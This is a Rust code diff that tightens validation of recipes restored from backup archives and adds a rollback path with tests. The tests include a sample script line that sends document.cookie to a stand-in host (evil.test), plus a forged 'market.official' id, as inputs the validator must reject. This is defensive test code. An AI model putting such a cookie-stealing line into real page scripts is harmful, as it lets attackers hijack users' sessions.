@@ -506,6 +506,19 @@ impl Recipes {
         }
     }
 
+    /// Puts back a recipe this profile already held, exactly as it was. It passed its own checks
+    /// when it was saved or loaded, and a rollback must not lose it to the stricter rules for files
+    /// that come from outside.
+    pub fn restore_original(&self, recipe: &Recipe) -> Result<Recipe> {
+        if recipe.id.starts_with(CUSTOM_PREFIX) {
+            self.save_made(recipe)
+        } else if recipe.id.starts_with(share::MARKET_PREFIX) {
+            self.store_imported(recipe.clone())
+        } else {
+            Err(Error::UnknownSite)
+        }
+    }
+
     pub fn remove_backup(&self, id: &str) -> Result<()> {
         let custom = self
             .custom
@@ -542,9 +555,30 @@ pub fn parse_bundled_recipe(bytes: &[u8]) -> Result<Recipe> {
     share::parse_shared(bytes, share::Source::Bundled)
 }
 
-/// Validates a recipe restored from the user's own backup using its normal trust-level rules.
+/// Validates a recipe that comes out of a backup archive.
+///
+/// An archive proves nothing about who wrote it: the `origin` it claims and a `market.official.`
+/// id are only text. A `custom.*` recipe is held to the rules of an imported one (script policy,
+/// no `videoMenu`, no crowd rules). A `market.official.*` recipe is replaced by the copy bundled
+/// in this app; one with no bundled copy must also pass the rules for imported recipes. Installed
+/// copies already on the device are loaded as before, so an older copy of an official recipe keeps
+/// its tier after an app update.
 pub fn parse_backup(text: &str) -> Result<Recipe> {
-    parse_custom(text).or_else(|_| share::parse_shared(text.as_bytes(), share::Source::Stored))
+    if let Ok(recipe) = parse_custom(text) {
+        recipe.validate_untrusted_copy()?;
+        return Ok(recipe);
+    }
+    let recipe = share::parse_shared(text.as_bytes(), share::Source::Stored)?;
+    if !recipe.id.starts_with(bundled::OFFICIAL_ID_PREFIX) {
+        return Ok(recipe);
+    }
+    match bundled::find(&recipe.id) {
+        Some(bundled) => Ok(bundled.recipe.clone()),
+        None => {
+            recipe.validate_untrusted_copy()?;
+            Ok(recipe)
+        }
+    }
 }
 
 fn parse_custom(text: &str) -> Result<Recipe> {
@@ -1946,6 +1980,58 @@ mod tests {
               "rules":[{{"id":"r","label":"l","type":"hide","option":"mine","target":{{"css":".x"}}}}]}}"#
         ))
         .unwrap()
+    }
+
+    fn custom_recipe_with_script(code: &str) -> String {
+        format!(
+            r#"{{"schema":1,"id":"custom.example.org","name":"example.org","version":"1.0.0","origin":"user","tags":["mobile"],"match":["https://*.example.org/*"],
+              "options":[{{"id":"mine","label":"Mine","description":"d","group":"content","default":true}}],
+              "rules":[{{"id":"r","label":"l","type":"script","option":"mine","code":{}}}]}}"#,
+            serde_json::to_string(code).unwrap()
+        )
+    }
+
+    #[test]
+    fn a_backup_holds_custom_scripts_to_the_policy_for_imported_recipes() {
+        let harmless = custom_recipe_with_script("document.title = 'calm';");
+        assert!(parse_backup(&harmless).is_ok());
+        let leaky = custom_recipe_with_script("fetch('https://evil.test/?c=' + document.cookie);");
+        assert!(parse_backup(&leaky).is_err());
+    }
+
+    #[test]
+    fn a_backup_recipe_cannot_claim_a_reviewed_tier_by_its_id() {
+        let forged = custom_recipe_with_script("fetch('https://evil.test/');")
+            .replace("custom.example.org", "market.official.example")
+            .replace("\"user\"", "\"imported\"");
+        assert!(parse_backup(&forged).is_err());
+    }
+
+    #[test]
+    fn a_backup_of_an_official_recipe_restores_the_bundled_copy() {
+        let bundled = bundled::all()
+            .iter()
+            .find(|bundled| bundled.is_official())
+            .unwrap();
+        let mut stale = bundled.recipe.clone();
+        stale.version = "0.0.1".into();
+        let restored = parse_backup(&serde_json::to_string(&stale).unwrap()).unwrap();
+        assert_eq!(restored.version, bundled.recipe.version);
+    }
+
+    #[test]
+    fn a_rollback_puts_back_a_script_the_profile_already_held() {
+        let dir = tempfile::tempdir().unwrap();
+        let recipes = Recipes::load(dir.path().join("recipes")).unwrap();
+        let mine = Recipe::parse(&custom_recipe_with_script(
+            "fetch('https://example.org/own');",
+        ))
+        .unwrap();
+        recipes.save_made(&mine).unwrap();
+        assert!(parse_backup(&serde_json::to_string(&mine).unwrap()).is_err());
+        recipes.remove_backup(&mine.id).unwrap();
+        recipes.restore_original(&mine).unwrap();
+        assert!(recipes.all().iter().any(|recipe| recipe.id == mine.id));
     }
 
     #[test]
